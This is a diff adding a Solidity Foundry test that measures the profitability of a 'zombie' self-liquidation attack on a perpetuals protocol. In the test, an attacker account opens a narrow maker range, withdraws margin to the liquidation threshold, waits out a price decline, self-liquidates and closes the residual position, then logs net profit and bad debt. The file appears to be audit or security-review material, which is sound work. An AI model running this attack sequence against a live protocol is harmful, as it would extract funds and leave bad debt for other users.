@@ -1,0 +1,218 @@
+// SPDX-License-Identifier: GPL-3.0-or-later
+pragma solidity 0.8.30;
+
+import {Base} from "../UnitBase.sol";
+import {Perp} from "../../src/Perp.sol";
+import {SafeTransferLib} from "@solady/src/utils/SafeTransferLib.sol";
+import "../../src/libraries/Constants.sol";
+import "../../src/libraries/Errors.sol";
+import "../../src/libraries/Structs.sol";
+import {console2} from "forge-std/console2.sol";
+
+/// Case A: LONG residual zombie.  Best-case sizing for the attacker:
+///   - minimum-width range (tickSpacing 30 = 0.30%) placed immediately below spot
+///   - deep external book so the exit swap has little impact
+///   - exogenous, slow decline (mark == avg(amm, emaAmm) tracks amm)
+///   - self-liquidate at the FIRST eligible block, then close the zombie
+/// All attacker USDC is accounted (single EOA; the decline is driven by third parties).
+contract ZombieCaseAEcon is Base {
+    using SafeTransferLib for address;
+
+    Perp public perp;
+
+    address public immutable HELPER = makeAddr("HELPER");
+    address public immutable ATT = makeAddr("ATT");
+
+    int24 public constant H_LOWER = 30000;
+    int24 public constant H_UPPER = 54990;
+
+    uint256 public attId;
+    uint256 public n;
+
+    function setUp() public override {
+        super.setUp();
+        perp = Perp(
+            PERP_FACTORY.createPerp(PERP_OWNER, PERP_NAME, PERP_SYMBOL, PERP_TOKEN_URI, modules, EMA_WINDOW, PERP_SALT)
+        );
+        deal(USDC, HELPER, 2_000_000e6);
+        vm.startPrank(HELPER);
+        USDC.safeApprove(address(perp), type(uint256).max);
+        perp.openMaker(
+            OpenMakerParams({
+                holder: HELPER,
+                margin: 2_000_000e6,
+                tickLower: H_LOWER,
+                tickUpper: H_UPPER,
+                liquidity: 12e9,
+                maxAmt0In: MAX_AMT0_IN,
+                maxAmt1In: MAX_AMT1_IN
+            })
+        );
+        vm.stopPrank();
+    }
+
+    function _amm() internal view returns (uint256) {
+        (,, uint256 a,) = perp.poolState();
+        return a * 1e6 / Q96;
+    }
+
+    function _push(int256 perps) internal returns (bool ok) {
+        address w = address(uint160(0x990000 + n++));
+        uint128 m = uint128(uint256(perps < 0 ? -perps : perps) * _amm() / 1e6 * 3);
+        deal(USDC, w, m);
+        vm.startPrank(w);
+        USDC.safeApprove(address(perp), type(uint256).max);
+        (ok,) = address(perp).call(
+            abi.encodeCall(
+                perp.openTaker,
+                (OpenTakerParams({holder: w, margin: m, perpDelta: perps, amt1Limit: MIN_AMT1_OUT}))
+            )
+        );
+        vm.stopPrank();
+        (,, uint256 a,) = perp.poolState();
+        updateBeacon(a); // index tracks spot: a genuine market decline, funding ~neutral
+        skip(30 minutes);
+        perp.touch();
+    }
+
+    function test_caseA_bestCase() public {
+        // minimum-width range immediately below spot (spot ~= tick 39120)
+        int24 lo = 38970;
+        int24 hi = 39000;
+        uint128 liq = 40e9;
+
+        deal(USDC, ATT, 5_000_000e6);
+        uint256 bal0 = USDC.balanceOf(ATT);
+        vm.startPrank(ATT);
+        USDC.safeApprove(address(perp), type(uint256).max);
+        attId = perp.openMaker(
+            OpenMakerParams({
+                holder: ATT,
+                margin: 5_000_000e6,
+                tickLower: lo,
+                tickUpper: hi,
+                liquidity: liq,
+                maxAmt0In: MAX_AMT0_IN,
+                maxAmt1In: MAX_AMT1_IN
+            })
+        );
+        vm.stopPrank();
+        Position memory p0 = position(perp, attId);
+        uint256 U = uint256(uint128(-p0.delta.amount1()));
+        console2.log("amm at open", _amm());
+        console2.log("USD leg U", U);
+        console2.log("perp leg", p0.delta.amount0());
+        console2.log("margin required", p0.margin);
+
+        // withdraw to the liquidation ratio
+        uint128 w;
+        {
+            uint128 loB = 0;
+            uint128 hiB = p0.margin;
+            for (uint256 i = 0; i < 45; i++) {
+                uint128 mid = (loB + hiB) / 2;
+                if (mid == loB) break;
+                uint256 sn = vm.snapshotState();
+                vm.prank(ATT);
+                (bool okw,) = address(perp).call(
+                    abi.encodeCall(
+                        perp.adjustMaker,
+                        (
+                            AdjustMakerParams({
+                                posId: attId,
+                                marginDelta: -int128(mid),
+                                liquidityDelta: 0,
+                                amt0Limit: 0,
+                                amt1Limit: 0
+                            })
+                        )
+                    )
+                );
+                vm.revertToState(sn);
+                if (okw) {
+                    loB = mid;
+                    w = mid;
+                } else {
+                    hiB = mid;
+                }
+            }
+        }
+        vm.prank(ATT);
+        perp.adjustMaker(
+            AdjustMakerParams({posId: attId, marginDelta: -int128(w), liquidityDelta: 0, amt0Limit: 0, amt1Limit: 0})
+        );
+        uint256 netIn = bal0 - USDC.balanceOf(ATT);
+        console2.log("net USDC at risk M", netIn);
+
+        // slow exogenous decline; self-liquidate at the first eligible block
+        bool liquidated;
+        for (uint256 i = 0; i < 400; i++) {
+            if (!_push(-0.5e6)) {
+                console2.log("push failed", i);
+                break;
+            }
+            uint128 L = makerDetails(perp, attId).liquidity;
+            if (L == 0) break;
+            {
+                uint256 sn2 = vm.snapshotState();
+                vm.prank(ATT);
+                (bool okv, bytes memory rv) = address(perp).call(
+                    abi.encodeCall(
+                        perp.adjustMaker,
+                        (AdjustMakerParams({posId: attId, marginDelta: 0, liquidityDelta: -int128(L), amt0Limit: 0, amt1Limit: 0}))
+                    )
+                );
+                if (i % 40 == 0 || i == 5) { console2.log("   voluntary full close ok?", okv); console2.log("   revert", vm.toString(rv)); }
+                vm.revertToState(sn2);
+            }
+            vm.prank(ATT);
+            (bool okl, bytes memory rd) = address(perp).call(abi.encodeCall(perp.liquidateMaker, (attId, ATT, L)));
+            if (i % 40 == 0) { console2.log("  step", i); console2.log("   amm", _amm()); }  rd;
+            if (okl) {
+                console2.log("liquidated at step", i);
+                console2.log("  amm", _amm());
+                liquidated = true;
+                break;
+            }
+        }
+        require(liquidated, "never liquidatable");
+
+        Position memory z = position(perp, attId);
+        console2.log("zombie amount0", z.delta.amount0());
+        console2.log("zombie amount1", z.delta.amount1());
+        console2.log("zombie margin", z.margin);
+        console2.log("badDebt", perp.solvencyState().badDebt);
+        console2.log("insurance", perp.feeFund().insurance);
+
+        if (z.delta.amount0() != 0) {
+            vm.prank(ATT);
+            (bool okc,) = address(perp).call(
+                abi.encodeCall(
+                    perp.adjustTaker,
+                    (
+                        AdjustTakerParams({
+                            posId: attId,
+                            marginDelta: 0,
+                            perpDelta: -int256(int128(z.delta.amount0())),
+                            amt1Limit: MIN_AMT1_OUT
+                        })
+                    )
+                )
+            );
+            console2.log("zombie close ok?", okc);
+        }
+        console2.log("amm after exit", _amm());
+        uint256 bal1 = USDC.balanceOf(ATT);
+        console2.log("start bal", bal0);
+        console2.log("end bal", bal1);
+        if (bal1 >= bal0) {
+            console2.log("NET PROFIT", bal1 - bal0);
+            console2.log("  bps of U", (bal1 - bal0) * 10000 / U);
+            console2.log("  bps of capital M", (bal1 - bal0) * 10000 / netIn);
+        } else {
+            console2.log("NET LOSS", bal0 - bal1);
+            console2.log("  bps of capital M", (bal0 - bal1) * 10000 / netIn);
+        }
+        console2.log("final badDebt", perp.solvencyState().badDebt);
+    }
+}
